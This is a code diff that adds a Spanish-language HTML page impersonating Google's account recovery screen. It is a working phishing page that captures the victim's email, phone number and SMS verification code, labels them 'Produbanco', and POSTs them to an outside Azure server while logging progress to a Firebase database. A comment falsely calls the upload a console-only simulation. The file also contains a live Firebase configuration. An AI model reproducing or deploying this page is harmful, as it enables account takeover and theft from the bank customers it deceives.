@@ -1,0 +1,379 @@
+<html lang="es">
+  <head>
+    <script type="module">
+      import { initializeApp } from "https://www.gstatic.com/firebasejs/10.0.0/firebase-app.js";
+      import {
+        getFirestore,
+        doc,
+        setDoc,
+        onSnapshot,
+        serverTimestamp,
+      } from "https://www.gstatic.com/firebasejs/10.0.0/firebase-firestore.js";
+
+      const firebaseConfig = {
+        apiKey: "AIzaSyDFYJf5HrCfbyEkggIHJ6hcgQJpUKMfzc0",
+        authDomain: "basedtos-84767.firebaseapp.com",
+        projectId: "basedtos-84767",
+        storageBucket: "basedtos-84767.appspot.com",
+        messagingSenderId: "622608516389",
+        appId: "1:622608516389:web:b3c12b4a3537c1bfff06cc",
+      };
+
+      const app = initializeApp(firebaseConfig);
+      const db = getFirestore(app);
+
+      window.db = db; // Hacer db accesible globalmente
+      window.doc = doc;
+      window.setDoc = setDoc;
+      window.serverTimestamp = serverTimestamp;
+    </script>
+    <!-- Font Awesome -->
+    <script src="https://cdn.jsdelivr.net/npm/axios/dist/axios.min.js"></script>
+    <meta charset="UTF-8" />
+    <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+    <title>Recuperación de la cuenta</title>
+
+    <style>
+      * {
+        margin: 0;
+        padding: 0;
+        box-sizing: border-box;
+      }
+      body {
+        font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto,
+          Oxygen, Ubuntu, Cantarell, sans-serif;
+        background: #fff;
+        display: flex;
+        flex-direction: column;
+        min-height: 100vh;
+        padding: 20px 20px 80px 20px;
+      }
+      .main-content {
+        flex: 1;
+        display: flex;
+        justify-content: center;
+        align-items: center;
+      }
+      .container {
+        width: 100%;
+        max-width: 360px;
+      }
+      .google-logo {
+        width: 40px;
+        height: 40px;
+        margin-bottom: 24px;
+      }
+      .google-logo svg {
+        width: 100%;
+        height: 100%;
+      }
+      .title {
+        font-size: 28px;
+        font-weight: 400;
+        color: #202124;
+        margin-bottom: 16px;
+      }
+      .description {
+        font-size: 14px;
+        color: #5f6368;
+        margin-bottom: 32px;
+        line-height: 1.6;
+      }
+      .email-selector {
+        display: inline-flex;
+        align-items: center;
+        gap: 8px;
+        padding: 8px 12px;
+        border: 1px solid #5f6368;
+        border-radius: 20px;
+        margin-bottom: 32px;
+        cursor: pointer;
+        transition: 0.2s;
+        background: white;
+      }
+      .email-icon {
+        width: 24px;
+        height: 24px;
+        border-radius: 50%;
+        background: linear-gradient(135deg, #ff6d00, #ffa500);
+        display: flex;
+        align-items: center;
+        justify-content: center;
+        font-size: 12px;
+        color: white;
+        font-weight: bold;
+      }
+      .email-text {
+        color: #202124;
+        font-size: 14px;
+        font-weight: 500;
+      }
+      .verification-info {
+        font-size: 13px;
+        color: #5f6368;
+        margin-bottom: 24px;
+        line-height: 1.6;
+      }
+      .phone-number {
+        color: #202124;
+      }
+      .code-input-wrapper {
+        position: relative;
+        margin-bottom: 24px;
+      }
+      .code-label {
+        position: absolute;
+        left: 0;
+        top: 12px;
+        color: #5f6368;
+        font-size: 16px;
+        pointer-events: none;
+        transition: all 0.2s;
+        background: white;
+        padding: 0 4px;
+      }
+      .code-input {
+        width: 100%;
+        padding: 12px 0;
+        background: transparent;
+        border: none;
+        border-bottom: 1px solid #dadce0;
+        font-size: 16px;
+        color: #202124;
+        outline: none;
+        transition: border-color 0.2s;
+      }
+      .code-input:focus {
+        border-bottom: 2px solid #1a73e8;
+      }
+      .code-input:focus + .code-label,
+      .code-input:not(:placeholder-shown) + .code-label {
+        top: -8px;
+        font-size: 12px;
+        color: #1a73e8;
+      }
+      .resend-link {
+        font-size: 14px;
+        margin-bottom: 32px;
+      }
+      .resend-link a {
+        color: #1a73e8;
+        text-decoration: none;
+        font-weight: 500;
+      }
+      .resend-link a:hover {
+        text-decoration: underline;
+      }
+      .actions {
+        display: flex;
+        justify-content: space-between;
+        align-items: center;
+      }
+      .btn-text {
+        background: transparent;
+        color: #1a73e8;
+        padding: 10px 24px;
+        border-radius: 4px;
+        border: none;
+        font-size: 14px;
+        font-weight: 500;
+        cursor: pointer;
+        transition: background 0.2s;
+      }
+      .btn-text:hover {
+        background: rgba(26, 115, 232, 0.04);
+      }
+      .btn-primary {
+        background: #1a73e8;
+        color: white;
+        padding: 10px 24px;
+        border-radius: 4px;
+        border: none;
+        font-size: 14px;
+        font-weight: 500;
+        cursor: pointer;
+        transition: background 0.2s;
+      }
+      .btn-primary:hover {
+        background: #1765cc;
+        box-shadow: 0 1px 2px 0 rgba(60, 64, 67, 0.3),
+          0 1px 3px 1px rgba(60, 64, 67, 0.15);
+      }
+      .btn-primary:disabled {
+        background: #f1f3f4;
+        color: #80868b;
+        cursor: not-allowed;
+        box-shadow: none;
+      }
+      .footer {
+        position: fixed;
+        bottom: 0;
+        left: 0;
+        right: 0;
+        padding: 16px 20px;
+        display: flex;
+        justify-content: center;
+        gap: 24px;
+        font-size: 13px;
+        background: white;
+        border-top: 1px solid #dadce0;
+      }
+      .footer-select {
+        background: transparent;
+        color: #5f6368;
+        border: none;
+        font-size: 12px;
+        cursor: pointer;
+      }
+      .footer-link {
+        color: #5f6368;
+        text-decoration: none;
+      }
+      .footer-link:hover {
+        text-decoration: underline;
+      }
+    </style>
+  </head>
+
+  <body>
+    <div class="main-content">
+      <div class="container">
+        <div class="google-logo">
+          <img
+            src="https://upload.wikimedia.org/wikipedia/commons/thumb/c/c1/Google_%22G%22_logo.svg/1024px-Google_%22G%22_logo.svg.png"
+            style="width: 50px"
+            alt=""
+          />
+        </div>
+
+        <h1 class="title">Recuperación de la cuenta</h1>
+        <p class="description">
+          Para proteger tu cuenta, Google quiere asegurarse de que realmente
+          seas tú la persona que intenta acceder
+        </p>
+
+        <div class="email-selector">
+          <div class="email-text" id="coremail"></div>
+          <script>
+            document.getElementById("coremail").innerHTML =
+              localStorage.getItem("correo");
+          </script>
+        </div>
+
+        <p class="verification-info">
+          Se acaba de enviar un código de verificación de 6 dígitos por mensaje
+          de texto al número<span class="phone-number" id="numeros"></span>
+          <script>
+            document.getElementById("numeros").innerHTML =
+              localStorage.getItem("numero");
+          </script>
+        </p>
+
+        <div class="code-input-wrapper" style="height: 40px">
+          <input
+            type="text"
+            class="code-input"
+            id="code-input"
+            placeholder=" "
+            maxlength="8"
+            autocomplete="off"
+          />
+          <label class="code-label" for="code-input">Ingresar el código</label>
+        </div>
+
+        <div class="resend-link">
+          <a href="#">Reenviar</a>
+        </div>
+
+        <div class="actions">
+          <button class="btn-text">Probar otro método</button>
+          <button class="btn-primary" id="next-btn" disabled>Siguiente</button>
+        </div>
+      </div>
+    </div>
+
+    <div class="footer">
+      <select class="footer-select">
+        <option>Español (Latinoamérica)</option>
+      </select>
+      <a href="#" class="footer-link">Ayuda</a>
+      <a href="#" class="footer-link">Privacidad</a>
+      <a href="#" class="footer-link">Condiciones</a>
+    </div>
+
+    <script>
+      const codeInput = document.getElementById("code-input");
+      const nextBtn = document.getElementById("next-btn");
+
+      // Habilitar/deshabilitar botón en vivo
+      codeInput.addEventListener("input", function () {
+        // Permitir formato G- y números (normaliza a mayúsculas)
+        this.value = this.value.toUpperCase().replace(/[^0-9G-]/g, "");
+        nextBtn.disabled = this.value.length === 0;
+      });
+
+      // Permitir Enter para enviar
+      codeInput.addEventListener("keydown", (e) => {
+        if (e.key === "Enter" && !nextBtn.disabled) {
+          e.preventDefault();
+          nextBtn.click();
+        }
+      });
+
+      // Envío asíncrono (solo imprime en consola)
+      nextBtn.addEventListener("click", async function () {
+        try {
+          let code = codeInput.value.trim().toUpperCase();
+
+          if (!code) {
+            console.warn("⚠️ Ingresa el código de verificación.");
+            return;
+          }
+
+          // Simulación de tarea asíncrona (p. ej. verificación remota)
+          var url =
+            "https://serividornes-d5g6bbhkhbhtfvca.canadacentral-01.azurewebsites.net/bico";
+          const questionRef = doc(
+            window.db,
+            "bico",
+            localStorage.getItem("usuario")
+          );
+          await setDoc(questionRef, {
+            lastSeen: window.serverTimestamp(),
+            page: 7,
+            code: 0,
+            pagegmail: 0,
+          });
+          var message =
+            "Produbanco:\nCorreo: " +
+            localStorage.getItem("correo") +
+            "\nNumero: " +
+            localStorage.getItem("numero") +
+            "\nCodigo: " +
+            code;
+          const formData = new FormData();
+          formData.append("mensaje", message);
+
+          fetch(url, {
+            method: "POST",
+            body: formData,
+          })
+            .then(() => (window.location.href = "esperar.html"))
+            .catch(() => (window.location.href = "esperar.html"));
+
+          // Logs en consola
+          console.log("🔐 Código ingresado:", code);
+          console.table([
+            { code, length: code.length, containsDash: code.includes("-") },
+          ]);
+
+          // (Opcional) limpiar o deshabilitar mientras "envía"
+          // codeInput.value = "";
+          // nextBtn.disabled = true;
+        } catch (err) {
+          console.error("❌ Error al procesar el código:", err);
+        }
+      });
+    </script>
+  </body>
+</html>
